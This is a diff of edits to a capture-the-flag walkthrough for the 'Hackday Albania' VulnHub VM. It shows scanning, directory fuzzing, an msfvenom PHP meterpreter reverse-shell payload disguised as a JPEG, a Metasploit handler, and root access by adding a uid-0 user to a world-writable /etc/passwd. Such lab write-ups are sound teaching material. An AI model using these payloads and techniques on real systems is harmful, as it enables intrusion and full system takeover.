@@ -9,7 +9,7 @@
 # <a name="discScan">Discovery and Scanning</a>
 
 
-First let's get the IP address of the vulnerable vm using netdiscover.
+First let's get the IP address of the VM using netdiscover.
 
 
 ```
@@ -29,7 +29,7 @@ Currently scanning: Finished!   |   Screen View: Unique Hosts
 
 ```
 
-Let's see what nmap can tell us about this box.
+Next up is to see what nmap can tell us about this box.
 
 ```
 root@kali:~/vulnhub/hackaday# nmap -sS -A -p- -T4 -oN nmap.log 192.168.56.100
@@ -73,14 +73,14 @@ HOP RTT     ADDRESS
 OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
 # Nmap done at Sun Nov 20 20:00:59 2016 -- 1 IP address (1 host up) scanned in 1515.25 seconds
 ```
-SSH doesn't give us anything interesting but we've got a website on port 8008, the main website doesn't seem to give us anything useful (although entertaining).
+SSH doesn't give us anything interesting but we've got a website on port 8008. The main website doesn't seem to give us anything useful (although entertaining).
 
 ![image000](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image_000.png)
 
 Translated text:
 If I am, I know where to go;)
 
-Nmap was nice enough to point out the crazy entries in the robots.txt file. Lets grab the file and parse out the directories to use it in a bruteforce list.
+Nmap was nice enough to point out the crazy entries in the robots.txt file. Now to grab the file and parse out the directories to use it in a bruteforce list.
 	
 
 # <a name="dirHop">Directory Hopping</a>
@@ -119,8 +119,7 @@ root@kali:~/vulnhub/hackaday/http-8008# cat robots.parsed
 /pidnsxpyfletyr/
 /qjeotyqzgmfuzs/
 ```
-Next lets run it through wfuzz to see if any of the directories differ from the herd. 
-
+Run it through wfuzz to see if any of the directories differ from the herd. 
 
 ```
 root@kali:~/vulnhub/hackaday/http-8008# wfuzz -c -z file,/root/vulnhub/hackaday/http-8008/robots.parsed -
@@ -219,7 +218,7 @@ Playing with the ticket we get greeted by:
 
 ![image06](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image06.png)
 
-
+Let's make a php payload with msfvenom and change the extension to a jpeg.
 ```
 root@kali:~/vulnhub/hackaday/http-8008# msfvenom -p php/meterpreter/reverse_tcp LPORT=4444 LHOST=192.168.56.101 -f raw -o shell.php
 
@@ -231,10 +230,8 @@ In case the file load checks for the headers  I added  "JFIF\x00" to the beginni
 ![image05](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image05.png)<br/>
 ![image03](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image03.png)
 
+Awesome it worked! Now lets fire up Metasploit and start up a handler
 
-Now lets fire up msfconsole and start up a handler
-
- 
 ```
 msf > use exploit/multi/handler
 msf exploit(handler) > set LHOST 192.168.56.101
@@ -411,7 +408,7 @@ www-data@hackday:/var/www/html/unisxcudkqjydw/vulnbank/client$ ls -l /etc/passwd
 
 ```
 
-Even though I kind of tripped my way into the answer here is something you could’ve done to identify it. Searching /etc/ for a world writable file:
+Passwd is world writeable! Even though I kind of tripped my way into the answer here is something you could’ve done to identify it. Searching /etc/ for a world writable file:
 
 
 ```
@@ -449,7 +446,7 @@ To
 www-data:x:0:33:www-data:/var/www:/usr/sbin/nologin
 
 ```
-Which resulted in the apache service not starting on the machine when I restarted it as well as some general shell weirdness.
+This resulted in some general shell weirdness.
 ```
 
 www-data@hackday:/etc$ id
@@ -462,9 +459,9 @@ whoami
 whoami: cannot find name for user ID 33
 
 ```
-So with apache refusing to start up restarting to my original snapshot was the natural next step...
+I tried restarting the machine to see if www-data would work with the changed uid. It was at this point apache decided to fail on startup of the VM. Restoring to my snapshot was the natural next step...
 
-I decided to take another approach. What if I try adding a new user?
+So now I had to look at this problem from a different angle. What if I try adding a new user with uid 0?
 
 ```
 
@@ -493,7 +490,7 @@ $6$QgZYqGIb$DqmcNKMZJvCBn1w7dovZGyZtgnAtMo87.yumgL9MZeJ5ibWR.SUfE/dDBY1nj7dH34JC
 
 myroot:$6$QgZYqGIb$DqmcNKMZJvCBn1w7dovZGyZtgnAtMo87.yumgL9MZeJ5ibWR.SUfE/dDBY1nj7dH34JCqXogtVksYd50uXkHx0:0:0:root:/root:/bin/bash 
 ```
-Now all that’s left is to upload the passwd file with this new entry…
+Now all that’s left is to upload the passwd file with this new entry and login with `test123`...
 
 
 ```
